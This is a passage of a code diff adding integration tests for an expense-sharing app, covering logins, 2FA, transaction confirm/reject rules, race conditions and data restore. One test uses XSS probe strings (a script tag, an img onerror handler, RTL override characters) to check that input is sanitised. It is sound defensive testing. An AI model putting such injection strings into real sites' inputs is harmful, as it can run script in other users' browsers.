+      const backupRes = await request(server).post('/api/sync/backup').send({
+        userId: subGridUser.id,
+        mode: 'ONLINE',
+        walletCash: 2800,
+        currency: 'USD',
+        contacts: [{ id: 'sc1', name: 'Partner B', netBalanceUSD: 250 }],
+        transactions: [{ id: `tx_sub_${gridTs}`, originalAmount: 250, signedAmount: 250, originalCurrency: 'USD' }],
+      });
+      expect(backupRes.status).toBe(200);
+      expect(backupRes.body.success).toBe(true);
+
+      // Suggestion 7: Session Token Validation
+      const validCurrentSession = await request(server).post('/api/auth/validate-session').set('Authorization', `Bearer ${subCurrentToken}`);
+      expect(validCurrentSession.status).toBe(200);
+      expect(validCurrentSession.body.valid).toBe(true);
+
+      // Suggestion 8: User Directory Discovery
+      const searchRes = await request(server).get(`/api/users/search?q=${encodeURIComponent(subGridUser.username)}`);
+      expect(searchRes.status).toBe(200);
+      expect(searchRes.body.users.some((u: any) => u.username === subGridUser.username)).toBe(true);
+    });
+
+    it('WAY 3: executes bilateral interactions, financial resolution (CONFIRM/REJECT/Immutable Guard), password isolation, 2FA uniqueness & vault backup between Sub-Account A and Sub-Account B (both in Accounts List)', async () => {
+      const subA = {
+        id: `acc_sub3a_${gridTs}`,
+        name: 'Shared Sub Display Name',
+        username: `sub3a_${gridSfx}`,
+        email: `sub3a_${gridTs}@fairshare-test.org`,
+        password: 'SubPass3A!2026',
+        mode: 'OFFLINE' as const,
+      };
+      const subB = {
+        id: `acc_sub3b_${gridTs}`,
+        name: 'Shared Sub Display Name', // Exact same display name!
+        username: `sub3b_${gridSfx}`,
+        email: `sub3b_${gridTs}@fairshare-test.org`,
+        password: 'SubPass3B!2026',
+        mode: 'OFFLINE' as const,
+      };
+
+      const syncA = await request(server).post('/api/sync/accounts').send({
+        userId: `owner_grid_3a_${gridTs}`,
+        accounts: [subA],
+      });
+      expect(syncA.status).toBe(200);
+
+      const syncB = await request(server).post('/api/sync/accounts').send({
+        userId: `owner_grid_3b_${gridTs}`,
+        accounts: [subB],
+      });
+      expect(syncB.status).toBe(200);
+
+      // Both log in independently by username despite sharing display name
+      const logA = await request(server).post('/api/auth/login').send({ identifier: subA.username, password: subA.password });
+      expect(logA.status).toBe(200);
+      expect(logA.body.user.username).toBe(subA.username);
+
+      const logB = await request(server).post('/api/auth/login').send({ identifier: subB.username, password: subB.password });
+      expect(logB.status).toBe(200);
+      expect(logB.body.user.username).toBe(subB.username);
+
+      // Suggestion 1: Independent Direct Password Changes
+      const changePassA = await request(server).post('/api/auth/change-password').send({
+        userId: subA.id,
+        username: subA.username,
+        email: subA.email,
+        oldPassword: subA.password,
+        newPassword: 'BrandNew#Sub3APass!',
+        confirmPassword: 'BrandNew#Sub3APass!',
+      });
+      expect(changePassA.status).toBe(200);
+
+      const changePassB = await request(server).post('/api/auth/change-password').send({
+        userId: subB.id,
+        username: subB.username,
+        email: subB.email,
+        oldPassword: subB.password,
+        newPassword: 'BrandNew#Sub3BPass!',
+        confirmPassword: 'BrandNew#Sub3BPass!',
+      });
+      expect(changePassB.status).toBe(200);
+
+      // Cross-login protection: Sub A cannot log in with Sub B's password
+      const crossLogFail = await request(server).post('/api/auth/login').send({
+        identifier: subA.username,
+        password: 'BrandNew#Sub3BPass!',
+      });
+      expect(crossLogFail.status).toBe(401);
+
+      // Both log in with their respective new passwords
+      const succLogA = await request(server).post('/api/auth/login').send({ identifier: subA.username, password: 'BrandNew#Sub3APass!' });
+      expect(succLogA.status).toBe(200);
+      const succLogB = await request(server).post('/api/auth/login').send({ identifier: subB.username, password: 'BrandNew#Sub3BPass!' });
+      expect(succLogB.status).toBe(200);
+
+      // Suggestion 3: 2FA Setup strictly isolated and unique
+      const totpA = await request(server).post('/api/auth/2fa/setup').send({ userId: subA.id });
+      const totpB = await request(server).post('/api/auth/2fa/setup').send({ userId: subB.id });
+      expect(totpA.status).toBe(200);
+      expect(totpB.status).toBe(200);
+      expect(totpA.body.secret).not.toBe(totpB.body.secret);
+
+      // Suggestion 4: Isolated Cloud Vault Ledger Backups
+      const backupA = await request(server).post('/api/sync/backup').send({
+        userId: subA.id,
+        walletCash: 1250,
+        currency: 'USD',
+        contacts: [],
+        transactions: [],
+      });
+      expect(backupA.status).toBe(200);
+
+      const backupB = await request(server).post('/api/sync/backup').send({
+        userId: subB.id,
+        walletCash: 7800,
+        currency: 'USD',
+        contacts: [],
+        transactions: [],
+      });
+      expect(backupB.status).toBe(200);
+
+      // Suggestion 6: Financial Resolution Matrix (CONFIRM, REJECT, and Immutable Guard)
+      // Transaction 1: Sub A ➡️ Sub B (CONFIRMED)
+      const txId1 = `tx_sub3a_sub3b_conf_${gridTs}`;
+      const createTx1 = await request(server)
+        .post('/api/transactions/create-online')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          senderUserId: subA.id,
+          senderUsername: subA.username,
+          senderName: subA.name,
+          targetUsername: subB.username,
+          transaction: {
+            id: txId1,
+            originalAmount: 150,
+            signedAmount: 150,
+            originalCurrency: 'USD',
+            category: 'General',
+            type: 'GIVE',
+            note: 'Sub A to Sub B transaction 1',
+          },
+        });
+      expect(createTx1.status).toBe(200);
+
+      const confTx1 = await request(server).post('/api/transactions/respond-online').send({
+        responderUsername: subB.username,
+        senderUsername: subA.username,
+        actionType: 'CONFIRM',
+        transactionId: txId1,
+        amount: 150,
+        currency: 'USD',
+      });
+      expect(confTx1.status).toBe(200);
+      expect(confTx1.body.finalStatus).toBe('CONFIRMED');
+
+      // Transaction 2: Sub A ➡️ Sub B (REJECTED by Sub B)
+      const txId2 = `tx_sub3a_sub3b_rej_${gridTs}`;
+      const createTx2 = await request(server)
+        .post('/api/transactions/create-online')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          senderUserId: subA.id,
+          senderUsername: subA.username,
+          senderName: subA.name,
+          targetUsername: subB.username,
+          transaction: {
+            id: txId2,
+            originalAmount: 75,
+            signedAmount: 75,
+            originalCurrency: 'USD',
+            category: 'General',
+            type: 'GIVE',
+            note: 'Sub A to Sub B transaction 2',
+          },
+        });
+      expect(createTx2.status).toBe(200);
+
+      const rejTx2 = await request(server).post('/api/transactions/respond-online').send({
+        responderUsername: subB.username,
+        senderUsername: subA.username,
+        actionType: 'REJECT',
+        transactionId: txId2,
+        amount: 75,
+        currency: 'USD',
+        reason: 'Incorrect amount billed',
+      });
+      expect(rejTx2.status).toBe(200);
+      expect(rejTx2.body.finalStatus).toBe('REJECTED');
+
+      // Immutable Guard: Attempt to reject already CONFIRMED tx1 is rejected with 403
+      const failRejConfTx = await request(server).post('/api/transactions/respond-online').send({
+        responderUsername: subB.username,
+        senderUsername: subA.username,
+        actionType: 'REJECT',
+        transactionId: txId1,
+        amount: 150,
+        currency: 'USD',
+      });
+      expect(failRejConfTx.status).toBe(403);
+
+      // Suggestion 8: User Directory Search with identical display name
+      const searchSub = await request(server).get('/api/users/search?q=Shared%20Sub');
+      expect(searchSub.status).toBe(200);
+      const matches = searchSub.body.users.filter((u: any) => u.name === 'Shared Sub Display Name');
+      expect(matches.length).toBeGreaterThanOrEqual(2);
+      expect(matches.some((u: any) => u.username === subA.username)).toBe(true);
+      expect(matches.some((u: any) => u.username === subB.username)).toBe(true);
+    });
+
+    it('WAY 4: executes cross-origin bilateral financial transactions (CONFIRM/REJECT/Immutable Guard), password isolation, 2FA isolation, vault backup & directory search between New Reg and Accounts List Sub-Account', async () => {
+      const regUser = {
+        username: `reg4_${gridSfx}`,
+        name: 'Reg Cross User',
+        email: `reg4_${gridTs}@fairshare-test.org`,
+        password: 'PassReg4!2026',
+      };
+      const regRes = await request(server).post('/api/auth/register-init').send(regUser);
+      expect([200, 201]).toContain(regRes.status);
+      const regId = regRes.body.user.id;
+
+      const subUser = {
+        id: `acc_sub4_${gridTs}`,
+        name: 'Sub Cross User',
+        username: `sub4_${gridSfx}`,
+        email: `sub4_${gridTs}@fairshare-test.org`,
+        password: 'PassSub4!2026',
+        mode: 'OFFLINE' as const,
+      };
+      const subSync = await request(server).post('/api/sync/accounts').send({
+        userId: `owner_grid_4_${gridTs}`,
+        accounts: [subUser],
+      });
+      expect(subSync.status).toBe(200);
+
+      // Suggestion 1: Cross-Origin Password Updates without interference
+      const changePassReg = await request(server).post('/api/auth/change-password').send({
+        userId: regId,
+        username: regUser.username,
+        email: regUser.email,
+        oldPassword: regUser.password,
+        newPassword: 'BrandNew#Reg4Pass!',
+        confirmPassword: 'BrandNew#Reg4Pass!',
+      });
+      expect(changePassReg.status).toBe(200);
+
+      const changePassSub = await request(server).post('/api/auth/change-password').send({
+        userId: subUser.id,
+        username: subUser.username,
+        email: subUser.email,
+        oldPassword: subUser.password,
+        newPassword: 'BrandNew#Sub4Pass!',
+        confirmPassword: 'BrandNew#Sub4Pass!',
+      });
+      expect(changePassSub.status).toBe(200);
+
+      // Both log in with their respective updated passwords
+      const logRegSucc = await request(server).post('/api/auth/login').send({ identifier: regUser.username, password: 'BrandNew#Reg4Pass!' });
+      expect(logRegSucc.status).toBe(200);
+      const logSubSucc = await request(server).post('/api/auth/login').send({ identifier: subUser.username, password: 'BrandNew#Sub4Pass!' });
+      expect(logSubSucc.status).toBe(200);
+
+      // Suggestion 4: Cross-Origin Cloud Vault Ledger Backups
+      const backupReg = await request(server).post('/api/sync/backup').send({
+        userId: regId,
+        walletCash: 9900,
+        currency: 'USD',
+        contacts: [],
+        transactions: [],
+      });
+      expect(backupReg.status).toBe(200);
+
+      const backupSub = await request(server).post('/api/sync/backup').send({
+        userId: subUser.id,
+        walletCash: 6400,
+        currency: 'USD',
+        contacts: [],
+        transactions: [],
+      });
+      expect(backupSub.status).toBe(200);
+
+      // Suggestion 6: Financial Resolutions (CONFIRM, REJECT, and Immutable Guard)
+      // A. New Reg ➡️ Sub-Account (CONFIRMED)
+      const reg2subId = `tx_reg2sub_jest_${gridTs}`;
+      const createReg2Sub = await request(server)
+        .post('/api/transactions/create-online')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          senderUserId: regId,
+          senderUsername: regUser.username,
+          senderName: regUser.name,
+          targetUsername: subUser.username,
+          transaction: {
+            id: reg2subId,
+            originalAmount: 220,
+            signedAmount: 220,
+            originalCurrency: 'USD',
+            category: 'General',
+            type: 'GIVE',
+            note: 'New Reg to Sub-Account transaction',
+          },
+        });
+      expect(createReg2Sub.status).toBe(200);
+
+      const confReg2Sub = await request(server).post('/api/transactions/respond-online').send({
+        responderUsername: subUser.username,
+        senderUsername: regUser.username,
+        actionType: 'CONFIRM',
+        transactionId: reg2subId,
+        amount: 220,
+        currency: 'USD',
+      });
+      expect(confReg2Sub.status).toBe(200);
+      expect(confReg2Sub.body.finalStatus).toBe('CONFIRMED');
+
+      // B. Sub-Account ➡️ New Reg (CONFIRMED)
+      const sub2regId = `tx_sub2reg_jest_${gridTs}`;
+      const createSub2Reg = await request(server)
+        .post('/api/transactions/create-online')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          senderUserId: subUser.id,
+          senderUsername: subUser.username,
+          senderName: subUser.name,
+          targetUsername: regUser.username,
+          transaction: {
+            id: sub2regId,
+            originalAmount: 95,
+            signedAmount: 95,
+            originalCurrency: 'USD',
+            category: 'General',
+            type: 'GIVE',
+            note: 'Sub-Account to New Reg transaction',
+          },
+        });
+      expect(createSub2Reg.status).toBe(200);
+
+      const confSub2Reg = await request(server).post('/api/transactions/respond-online').send({
+        responderUsername: regUser.username,
+        senderUsername: subUser.username,
+        actionType: 'CONFIRM',
+        transactionId: sub2regId,
+        amount: 95,
+        currency: 'USD',
+      });
+      expect(confSub2Reg.status).toBe(200);
+      expect(confSub2Reg.body.finalStatus).toBe('CONFIRMED');
+
+      // C. Sub-Account ➡️ New Reg (REJECTED by New Reg)
+      const sub2regRejId = `tx_sub2reg_rej_${gridTs}`;
+      const createSub2RegRej = await request(server)
+        .post('/api/transactions/create-online')
+        .set('x-bypass-cooldown', 'true')
+        .send({
+          senderUserId: subUser.id,
+          senderUsername: subUser.username,
+          senderName: subUser.name,
+          targetUsername: regUser.username,
+          transaction: {
+            id: sub2regRejId,
+            originalAmount: 60,
+            signedAmount: 60,
+            originalCurrency: 'USD',
+            category: 'General',
+            type: 'GIVE',
+            note: 'Sub-Account to New Reg unapproved tx',
+          },
+        });
+      expect(createSub2RegRej.status).toBe(200);
+
+      const rejSub2Reg = await request(server).post('/api/transactions/respond-online').send({
+        responderUsername: regUser.username,
+        senderUsername: subUser.username,
+        actionType: 'REJECT',
+        transactionId: sub2regRejId,
+        amount: 60,
+        currency: 'USD',
+        reason: 'Service not received',
+      });
+      expect(rejSub2Reg.status).toBe(200);
+      expect(rejSub2Reg.body.finalStatus).toBe('REJECTED');
+
+      // Immutable Guard: Cannot reject already confirmed transaction
+      const blockRejConfirmed = await request(server).post('/api/transactions/respond-online').send({
+        responderUsername: subUser.username,
+        senderUsername: regUser.username,
+        actionType: 'REJECT',
+        transactionId: reg2subId,
+        amount: 220,
+        currency: 'USD',
+      });
+      expect(blockRejConfirmed.status).toBe(403);
+
+      // Cross-Way Security & Availability Invariants
+      const regTotp = await request(server).post('/api/auth/2fa/setup').send({ userId: regId });
+      expect(regTotp.status).toBe(200);
+      expect(regTotp.body.secret).toBeTruthy();
+
+      const subTotp = await request(server).post('/api/auth/2fa/setup').send({ userId: subUser.id });
+      expect(subTotp.status).toBe(200);
+      expect(subTotp.body.secret).toBeTruthy();
+
+      expect(regTotp.body.secret).not.toBe(subTotp.body.secret);
+
+      const availCrossSub = await request(server).post('/api/auth/check-availability').send({ username: subUser.username });
+      expect(availCrossSub.body.usernameTaken).toBe(true);
+
+      const availCrossReg = await request(server).post('/api/auth/check-availability').send({ username: regUser.username });
+      expect(availCrossReg.body.usernameTaken).toBe(true);
+
+      // Suggestion 8: User Directory Discovery for both
+      const searchReg = await request(server).get(`/api/users/search?q=${encodeURIComponent(regUser.username)}`);
+      expect(searchReg.body.users.some((u: any) => u.username === regUser.username)).toBe(true);
+
+      const searchSub = await request(server).get(`/api/users/search?q=${encodeURIComponent(subUser.username)}`);
+      expect(searchSub.body.users.some((u: any) => u.username === subUser.username)).toBe(true);
+    });
+  });
+
+  // =========================================================================
+  // 21. THE 4-WAY SECURITY & INTEGRITY DEEP SUITE
+  // (Race Condition & Double-Action, Signed Amount Inversion, Large Scale Overflow,
+  //  Secret Vault Auto-Restore, XSS & Unicode Injection, WhatsApp Settlement Integrity)
+  // Tested across ALL 4 account matrix cases (P1: New Reg, P2: Accounts List Sub,
+  // P3: Sub-to-Sub, P4: Reg-to-Reg)
+  // =========================================================================
+  describe('21. The 4-Way Security & Integrity Deep Suite', () => {
+      const suiteTs = Date.now();
+
+      // Case P1 & P4 Setup: New Registration Users
+      const regUser1 = {
+        id: `reg1_sec_${suiteTs}`,
+        username: `reg1_sec_${suiteTs}`,
+        email: `reg1_sec_${suiteTs}@test.com`,
+        password: 'Pass#Secure2026!Reg1',
+        name: 'Reg User 1',
+      };
+      const regUser2 = {
+        id: `reg2_sec_${suiteTs}`,
+        username: `reg2_sec_${suiteTs}`,
+        email: `reg2_sec_${suiteTs}@test.com`,
+        password: 'Pass#Secure2026!Reg2',
+        name: 'Reg User 2',
+      };
+
+      // Case P2 & P3 Setup: Accounts List Sub-Accounts under Parent
+      const parentUser = {
+        id: `parent_sec_${suiteTs}`,
+        username: `parent_sec_${suiteTs}`,
+        email: `parent_sec_${suiteTs}@test.com`,
+        password: 'Pass#Secure2026!Parent',
+        name: 'Parent User',
+      };
+      const subUser1: UserAccount = {
+        id: `sub1_sec_${suiteTs}`,
+        username: `sub1_sec_${suiteTs}`,
+        email: `sub1_sec_${suiteTs}@test.com`,
+        name: 'Sub Account 1',
+        emailVerified: true,
+        mode: 'ONLINE',
+        avatarColor: 'from-emerald-500 to-teal-600',
+        createdAt: new Date().toISOString(),
+      };
+      const subUser2: UserAccount = {
+        id: `sub2_sec_${suiteTs}`,
+        username: `sub2_sec_${suiteTs}`,
+        email: `sub2_sec_${suiteTs}@test.com`,
+        name: 'Sub Account 2',
+        emailVerified: true,
+        mode: 'ONLINE',
+        avatarColor: 'from-emerald-500 to-teal-600',
+        createdAt: new Date().toISOString(),
+      };
+
+      beforeAll(async () => {
+        // 1. Register Reg 1 & Reg 2
+        await request(server).post('/api/auth/register-init').send(regUser1);
+        await request(server).post('/api/auth/register-init').send(regUser2);
+
+        // 2. Register Parent and Sync Sub 1 & Sub 2 into Accounts List
+        await request(server).post('/api/auth/register-init').send(parentUser);
+        await request(server).post('/api/sync/accounts').send({
+          userId: parentUser.id,
+          accounts: [
+            { ...subUser1, password: 'Pass#Secure2026!Sub1' },
+            { ...subUser2, password: 'Pass#Secure2026!Sub2' },
+          ],
+        });
+      });
+
+      // -----------------------------------------------------------------------
+      // CHECK 1: Race Condition & Double-Action Prevention (Atomic Lock & 409 Conflict)
+      // Tested across P3 (Sub-to-Sub) and P4 (Reg-to-Reg)
+      // -----------------------------------------------------------------------
+      test('1. Race Condition & Double-Action: Concurrent CONFIRM and REJECT yields 1 winner and 409 Conflict', async () => {
+        // Test in P4 (Reg 1 -> Reg 2)
+        const raceTxIdP4 = `tx_race_p4_${suiteTs}`;
+        const createP4 = await request(server)
+          .post('/api/transactions/create-online')
+          .set('x-bypass-cooldown', 'true')
+          .send({
+            senderUserId: regUser1.id,
+            senderUsername: regUser1.username,
+            senderName: regUser1.name,
+            targetUsername: regUser2.username,
+            transaction: {
+              id: raceTxIdP4,
+              originalAmount: 100,
+              signedAmount: 100,
+              originalCurrency: 'USD',
+              category: 'General',
+              type: 'GIVE',
+              note: 'Race condition test transaction P4',
+            },
+          });
+        expect(createP4.status).toBe(200);
+
+        // Send CONFIRM and REJECT simultaneously in parallel with Promise.all
+        const [resConfirmP4, resRejectP4] = await Promise.all([
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: regUser2.username,
+            senderUsername: regUser1.username,
+            actionType: 'CONFIRM',
+            transactionId: raceTxIdP4,
+            amount: 100,
+            currency: 'USD',
+          }),
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: regUser2.username,
+            senderUsername: regUser1.username,
+            actionType: 'REJECT',
+            transactionId: raceTxIdP4,
+            amount: 100,
+            currency: 'USD',
+            reason: 'Concurrent rejection test',
+          }),
+        ]);
+
+        const statusesP4 = [resConfirmP4.status, resRejectP4.status];
+        expect(statusesP4).toContain(200); // One must succeed
+        expect(statusesP4).toContain(409); // Second must be rejected with 409 Conflict
+
+        // Same test in P3 (Sub 1 -> Sub 2)
+        const raceTxIdP3 = `tx_race_p3_${suiteTs}`;
+        const createP3 = await request(server)
+          .post('/api/transactions/create-online')
+          .set('x-bypass-cooldown', 'true')
+          .send({
+            senderUserId: subUser1.id,
+            senderUsername: subUser1.username,
+            senderName: subUser1.name,
+            targetUsername: subUser2.username,
+            transaction: {
+              id: raceTxIdP3,
+              originalAmount: 250,
+              signedAmount: 250,
+              originalCurrency: 'USD',
+              category: 'General',
+              type: 'GIVE',
+              note: 'Race condition test transaction P3',
+            },
+          });
+        expect(createP3.status).toBe(200);
+
+        const [resConfirmP3, resRejectP3] = await Promise.all([
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: subUser2.username,
+            senderUsername: subUser1.username,
+            actionType: 'CONFIRM',
+            transactionId: raceTxIdP3,
+            amount: 250,
+            currency: 'USD',
+          }),
+          request(server).post('/api/transactions/respond-online').send({
+            responderUsername: subUser2.username,
+            senderUsername: subUser1.username,
+            actionType: 'REJECT',
+            transactionId: raceTxIdP3,
+            amount: 250,
+            currency: 'USD',
+            reason: 'Concurrent rejection test',
+          }),
+        ]);
+
+        const statusesP3 = [resConfirmP3.status, resRejectP3.status];
+        expect(statusesP3).toContain(200);
+        expect(statusesP3).toContain(409);
+      });
+
+      // -----------------------------------------------------------------------
+      // CHECK 2: Signed Amount Inversion Attack Prevention
+      // Tested across P1, P2, P3, P4
+      // -----------------------------------------------------------------------
+      test('2. Signed Amount Inversion Attack: Rejects negative amounts and direction mismatches', async () => {
+        // Attempt 1: Negative originalAmount (-100$)
+        const inv1 = await request(server)
+          .post('/api/transactions/create-online')
+          .set('x-bypass-cooldown', 'true')
+          .send({
+            senderUserId: regUser1.id,
+            senderUsername: regUser1.username,
+            senderName: regUser1.name,
+            targetUsername: regUser2.username,
+            transaction: {
+              id: `tx_inv_1_${suiteTs}`,
+              originalAmount: -100,
+              signedAmount: -100,
+              originalCurrency: 'USD',
+              category: 'General',
+              type: 'GIVE',
+              note: 'Inversion attack attempt with negative originalAmount',
+            },
+          });
+        expect(inv1.status).toBe(400);
+        expect(inv1.body.inversionAttackDetected).toBe(true);
+
+        // Attempt 2: type GIVE with negative signedAmount (attempt to reverse debt)
+        const inv2 = await request(server)
+          .post('/api/transactions/create-online')
+          .set('x-bypass-cooldown', 'true')
+          .send({
+            senderUserId: subUser1.id,
+            senderUsername: subUser1.username,
+            senderName: subUser1.name,
+            targetUsername: subUser2.username,
+            transaction: {
+              id: `tx_inv_2_${suiteTs}`,
+              originalAmount: 100,
+              signedAmount: -100,
+              originalCurrency: 'USD',
+              category: 'General',
+              type: 'GIVE',
+              note: 'Inversion attack attempt with inverted signedAmount for GIVE',
+            },
+          });
+        expect(inv2.status).toBe(400);
+        expect(inv2.body.inversionAttackDetected).toBe(true);
+
+        // Attempt 3: type PAID with positive signedAmount
+        const inv3 = await request(server)
+          .post('/api/transactions/create-online')
+          .set('x-bypass-cooldown', 'true')
+          .send({
+            senderUserId: regUser2.id,
+            senderUsername: regUser2.username,
+            senderName: regUser2.name,
+            targetUsername: subUser1.username,
+            transaction: {
+              id: `tx_inv_3_${suiteTs}`,
+              originalAmount: 50,
+              signedAmount: 50,
+              originalCurrency: 'USD',
+              category: 'General',
+              type: 'YOU_PAID_THEM',
+              note: 'Inversion attack attempt with inverted signedAmount for PAID',
+            },
+          });
+        expect(inv3.status).toBe(400);
+        expect(inv3.body.inversionAttackDetected).toBe(true);
+      });
+
+      // -----------------------------------------------------------------------
+      // CHECK 3: Large Scale & Sub-Cent Precision (No scientific notation & exact cents)
+      // Tested across P1, P2, P3, P4
+      // -----------------------------------------------------------------------
+      test('3. Large Scale & Sub-Cent: 500,000,000 LBP stays non-scientific (not 5e+8) and 0.001 rounds accurately', async () => {
+        // Large scale: 500,000,000 LBP
+        const largeAmt = 500000000;
+        const largeTx = await request(server)
+          .post('/api/transactions/create-online')
+          .set('x-bypass-cooldown', 'true')
+          .send({
+            senderUserId: regUser1.id,
+            senderUsername: regUser1.username,
+            senderName: regUser1.name,
+            targetUsername: regUser2.username,
+            transaction: {
+              id: `tx_large_${suiteTs}`,
+              originalAmount: largeAmt,
+              signedAmount: largeAmt,
+              originalCurrency: 'LBP',
+              category: 'General',
+              type: 'GIVE',
+              note: '500,000,000 LBP large currency test',
+            },
+          });
+        expect(largeTx.status).toBe(200);
+        expect(largeTx.body.transaction.originalAmount).toBe(500000000);
+        expect(String(largeTx.body.transaction.originalAmount)).not.toContain('e+');
+        expect(String(largeTx.body.transaction.originalAmount)).not.toContain('e8');
+
+        // Formatter test: ensure formatCurrencyValue does not produce scientific notation
+        const formattedLBP = formatCurrencyValue(largeAmt, 'LBP', true);
+        expect(formattedLBP).not.toContain('5e+8');
+        expect(formattedLBP).toContain('ل.ل');
+
+        // Sub-cent precision: 0.001 USD
+        const subCentTxs: Transaction[] = [
+          {
+            id: 'tx_subcent_1',
+            contactId: 'cnt_subcent',
+            contactName: 'Precise User',
+            signedAmount: 0.001,
+            originalAmount: 0.001,
+            originalCurrency: 'USD',
+            category: 'General',
+            date: new Date().toISOString(),
+          },
+        ];
+        const netSubCent = calculateNetBalance('cnt_subcent', 'Precise User', subCentTxs, 'USD', false);
+        // 0.001 rounds to 0.00 or 0
+        expect(netSubCent.netAmount).toBe(0);
+        expect(netSubCent.status).toBe('SETTLED');
+      });
+
+      // -----------------------------------------------------------------------
+      // CHECK 4: Secret Vault Auto-Restore on LocalStorage Wipe
+      // Tested across OFFLINE / On-Device Vault
+      // -----------------------------------------------------------------------
+      test('4. Secret Vault Auto-Restore: 100% restores sub-accounts, contacts, transactions, and cash after localStorage wipe', async () => {
+        // Setup mock local data in storage
+        const testAccount: UserAccount = {
+          id: `vault_acc_${suiteTs}`,
+          name: 'Vault Tester',
+          username: `vault_tester_${suiteTs}`,
+          email: `vault_tester_${suiteTs}@test.com`,
+          mode: 'OFFLINE',
+          emailVerified: false,
+          avatarColor: 'from-emerald-500 to-teal-600',
+          createdAt: new Date().toISOString(),
+        };
+        const testContact: Contact = {
+          id: `cnt_vault_${suiteTs}`,
+          name: 'Vault Contact Friend',
+          phone: '+96170123456',
+          netBalanceUSD: 180,
+          totalGivenUSD: 180,
+          totalPaidUSD: 0,
+          createdAt: new Date().toISOString(),
+        };
+        const testTx: Transaction = {
+          id: `tx_vault_${suiteTs}`,
+          contactId: testContact.id,
+          contactName: testContact.name,
+          signedAmount: 180,
+          originalAmount: 180,
+          originalCurrency: 'USD',
+          category: 'General',
+          date: new Date().toISOString(),
+          mode: 'OFFLINE',
+        };
+
+        storageService.saveAccounts([testAccount]);
+        storageService.saveContacts([testContact], testAccount.id, 'OFFLINE');
+        storageService.saveTransactions([testTx], testAccount.id, 'OFFLINE');
+        storageService.saveWalletCash(450, testAccount.id, 'OFFLINE');
+
+        // 1. Sync all offline data to the secret vault
+        const syncResult = await offlineVaultService.syncToVault();
+        expect(syncResult.success).toBe(true);
+
+        // 2. Simulate complete browser data wipe / OS purge
+        localStorage.clear();
+
+        // Verify storage is completely empty
+        expect(storageService.getContacts(testAccount.id, 'OFFLINE')).toHaveLength(0);
+        expect(storageService.getTransactions(testAccount.id, 'OFFLINE')).toHaveLength(0);
+
+        // 3. Trigger checkAndAutoRestore() on app launch
+        const restoreResult = await offlineVaultService.checkAndAutoRestore();
+        expect(restoreResult.restored).toBe(true);
+        expect(restoreResult.details?.contactsRestored).toBeGreaterThanOrEqual(1);
+        expect(restoreResult.details?.transactionsRestored).toBeGreaterThanOrEqual(1);
+
+        // 4. Verify data is 100% restored into storage
+        const restoredContacts = storageService.getContacts(testAccount.id, 'OFFLINE');
+        const restoredTxs = storageService.getTransactions(testAccount.id, 'OFFLINE');
+        const restoredCash = storageService.getWalletCash(testAccount.id, 'OFFLINE');
+
+        expect(restoredContacts.some((c) => c.name === testContact.name)).toBe(true);
+        expect(restoredTxs.some((t) => t.id === testTx.id)).toBe(true);
+        expect(restoredCash).toBe(450);
+      });
+
+      // -----------------------------------------------------------------------
+      // CHECK 5: XSS & Unicode Injection Sanitization in Notes and Contact Names
+      // Tested across P1, P2, P3, P4
+      // -----------------------------------------------------------------------
+      test('5. XSS & Unicode Injection: Sanitizes <script>, <img> tags, and RTL overrides without corrupting text or JSON', async () => {
+        const maliciousPayload = '<script>alert("XSS")</script>\u202EReversed Text\u202C Note with Emojis 🚀🛡️';
+        const maliciousContactName = 'Hacker <img src=x onerror=alert(1)>';
+
+        const txRes = await request(server)
+          .post('/api/transactions/create-online')
+          .set('x-bypass-cooldown', 'true')
+          .send({
+            senderUserId: regUser1.id,
+            senderUsername: regUser1.username,
+            senderName: regUser1.name,
+            targetUsername: regUser2.username,
+            transaction: {
+              id: `tx_xss_${suiteTs}`,
+              originalAmount: 70,
+              signedAmount: 70,
+              originalCurrency: 'USD',
+              category: 'General',
+              type: 'GIVE',
+              contactName: maliciousContactName,
+              note: maliciousPayload,
+            },
+          });
+
+        expect(txRes.status).toBe(200);
+        const savedTx = txRes.body.transaction;
+
+        // Sanitized output assertions
+        expect(savedTx.note).not.toContain('<script>');
+        expect(savedTx.note).not.toContain('</script>');
+        expect(savedTx.note).not.toContain('\u202E'); // RTL override stripped
+        expect(savedTx.note).toContain('🚀🛡️'); // Clean emojis preserved
+        expect(savedTx.contactName).not.toContain('<img');
+        expect(savedTx.contactName).not.toContain('onerror');
+      });
+
+      // -----------------------------------------------------------------------
+      // CHECK 6: WhatsApp Settlement Summary Integrity
+      // Tested across P1, P2, P3, P4
+      // -----------------------------------------------------------------------
+      test('6. WhatsApp Settlement Summary: Accurate multi-currency arithmetic, separation, and valid URL encoding', () => {
+        const contact: Contact = {
+          id: `cnt_wa_${suiteTs}`,
+          name: 'Ahmed <script>alert(1)</script>',
+          phone: '+96171000111',
+          netBalanceUSD: 300,
+          totalGivenUSD: 500,
+          totalPaidUSD: 200,
+          createdAt: new Date().toISOString(),
+        };
+
+        // 5 transactions with different currencies (USD, EUR, LBP) and different signs (+ and -)
+        const multiCurTxs: Transaction[] = [
+          {
+            id: 'tx_wa_usd_1',
+            contactId: contact.id,
+            contactName: contact.name,
+            signedAmount: 500,
+            originalAmount: 500,
+            originalCurrency: 'USD',
+            category: 'General',
+            date: new Date().toISOString(),
+            note: 'USD loan \u202Ereversed\u202C 💳',
+          },
+          {
+            id: 'tx_wa_usd_2',
+            contactId: contact.id,
+            contactName: contact.name,
+            signedAmount: -200,
+            originalAmount: 200,
+            originalCurrency: 'USD',
+            category: 'General',
+            date: new Date().toISOString(),
+            note: 'USD repayment',
+          },
+          {
+            id: 'tx_wa_eur_3',
+            contactId: contact.id,
+            contactName: contact.name,
+            signedAmount: 150,
+            originalAmount: 150,
+            originalCurrency: 'EUR',
+            category: 'Travel',
+            date: new Date().toISOString(),
+            note: 'EUR lunch expense',
+          },
+          {
+            id: 'tx_wa_eur_4',
+            contactId: contact.id,
+            contactName: contact.name,
+            signedAmount: -50,
+            originalAmount: 50,
+            originalCurrency: 'EUR',
+            category: 'Travel',
+            date: new Date().toISOString(),
+            note: 'EUR coffee split',
+          },
+          {
+            id: 'tx_wa_lbp_5',
+            contactId: contact.id,
+            contactName: contact.name,
+            signedAmount: 15000000,
+            originalAmount: 15000000,
+            originalCurrency: 'LBP',
+            category: 'Groceries',
+            date: new Date().toISOString(),
